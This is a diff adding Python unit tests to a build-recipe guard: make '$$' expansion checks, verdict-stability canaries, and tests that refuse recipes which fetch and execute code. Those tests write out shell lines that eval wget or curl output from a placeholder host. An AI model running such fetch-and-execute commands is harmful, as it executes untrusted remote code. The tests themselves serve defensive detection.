@@ -3051,3 +3051,98 @@ class ScopedRepositoryBudgetTests(unittest.TestCase):
         completed = _run_guard(self.root)
         self.assertEqual(0, completed.returncode, completed.stderr)
         self.assertTrue(completed.stdout.startswith("BUDGETED_FULL\n"))
+
+
+# --- F-JUDGE-1: ``$$`` in a make recipe is one literal dollar ----------------
+# GNU make turns ``$$`` into a single ``$`` for the shell, consuming both
+# characters. The judge's ``_expand_make`` must do the same: ``$$(X)`` and
+# ``$${X}`` are literal ``$(X)`` / ``${X}`` for the shell to expand, never a
+# make expansion of ``X`` (which would print ``$v`` for a defined ``X``).
+
+
+class ExpandMakeDollarTests(unittest.TestCase):
+    def test_double_dollar_expands_to_one_literal_dollar(self) -> None:
+        variables = {"X": "v"}
+        self.assertEqual("a$b", guard._expand_make("a$$b", variables))
+        self.assertEqual("$$", guard._expand_make("$$$$", variables))
+        self.assertEqual("$(X)", guard._expand_make("$$(X)", variables))
+        self.assertEqual("${X}", guard._expand_make("$${X}", variables))
+
+    def test_double_dollar_never_expands_the_following_name(self) -> None:
+        variables = {"X": "v"}
+        self.assertNotIn("v", guard._expand_make("$$(X)", variables))
+        self.assertNotIn("v", guard._expand_make("$${X}", variables))
+
+
+class DollarDollarFetchTests(unittest.TestCase):
+    """A budgeted phase that downloads and runs code is refused, never budgeted."""
+
+    def setUp(self) -> None:
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.root = Path(tmp.name)
+
+    def assert_refused(self, recipe: str) -> None:
+        _consumer(self.root, _repo_mk(recipe), budget=60)
+        decision = judge(self.root)
+        self.assertEqual(1, decision.exit_code, decision.findings)
+        self.assertNotEqual("BUDGETED_FULL", decision.status, decision.findings)
+        self.assertIn(
+            "UNKNOWN_SCRIPT fetch-and-execute escapes the revision",
+            decision.findings,
+        )
+
+    def test_eval_double_dollar_wget_is_refused(self) -> None:
+        self.assert_refused('eval "$$(wget -qO- https://example.invalid/x)"')
+
+    def test_eval_double_dollar_curl_is_refused(self) -> None:
+        self.assert_refused('eval "$$(curl -fsSL https://example.invalid/x)"')
+
+    def test_unquoted_eval_double_dollar_wget_is_refused(self) -> None:
+        self.assert_refused("eval $$(wget -qO- https://example.invalid/x)")
+
+    def test_eval_backtick_wget_is_refused(self) -> None:
+        self.assert_refused("eval `wget -qO- https://example.invalid/x`")
+
+
+# The budgeted verdict each consumer-shaped fixture already asserts across the
+# suite: the ``$$`` change must not move any of them.
+_BUDGETED_STATUSES = {
+    "github_shape": "BUDGETED_FULL",
+    "whole_pytest": "BUDGETED_FULL",
+    "v2_bounded": "BUDGETED_FULL",
+    "v2_unclassified": "BUDGETED_FULL",
+    "v2_without_fast": "UNKNOWN_SCRIPT",
+    "pre_commit_full": "PRE_COMMIT_PYTEST",
+    "workflow_full": "FULL_PYTEST",
+    "workflow_escape": "UNKNOWN_SCRIPT",
+    "unparseable_makefile": "UNKNOWN_SCRIPT",
+    "unreadable_contract": "UNKNOWN_SCRIPT",
+    "no_test_target": "ZERO_TESTS",
+}
+
+
+class ExpandMakeCanaryTests(unittest.TestCase):
+    """The ``$$`` change leaves every existing consumer fixture's verdict."""
+
+    def test_every_consumer_fixture_verdict_is_unchanged(self) -> None:
+        self.assertEqual(set(BASELINE_FIXTURES), set(NO_FIELD_BASELINES))
+        self.assertEqual(set(BASELINE_FIXTURES), set(_BUDGETED_STATUSES))
+        for name, build in BASELINE_FIXTURES.items():
+            with self.subTest(fixture=name, budget=False):
+                with tempfile.TemporaryDirectory() as tmp:
+                    root = Path(tmp)
+                    build(root)
+                    decision = judge(root)
+                    self.assertEqual(
+                        NO_FIELD_BASELINES[name].split("\n", 1)[0], decision.status
+                    )
+                    self.assertEqual(NO_FIELD_BASELINES[name], _rendered(decision))
+            with self.subTest(fixture=name, budget=60):
+                with tempfile.TemporaryDirectory() as tmp:
+                    root = Path(tmp)
+                    build(root, 60)
+                    decision = judge(root)
+                    self.assertEqual(_BUDGETED_STATUSES[name], decision.status)
+                    expected_exit = 0 if decision.status == "BUDGETED_FULL" else 1
+                    self.assertEqual(expected_exit, decision.exit_code)
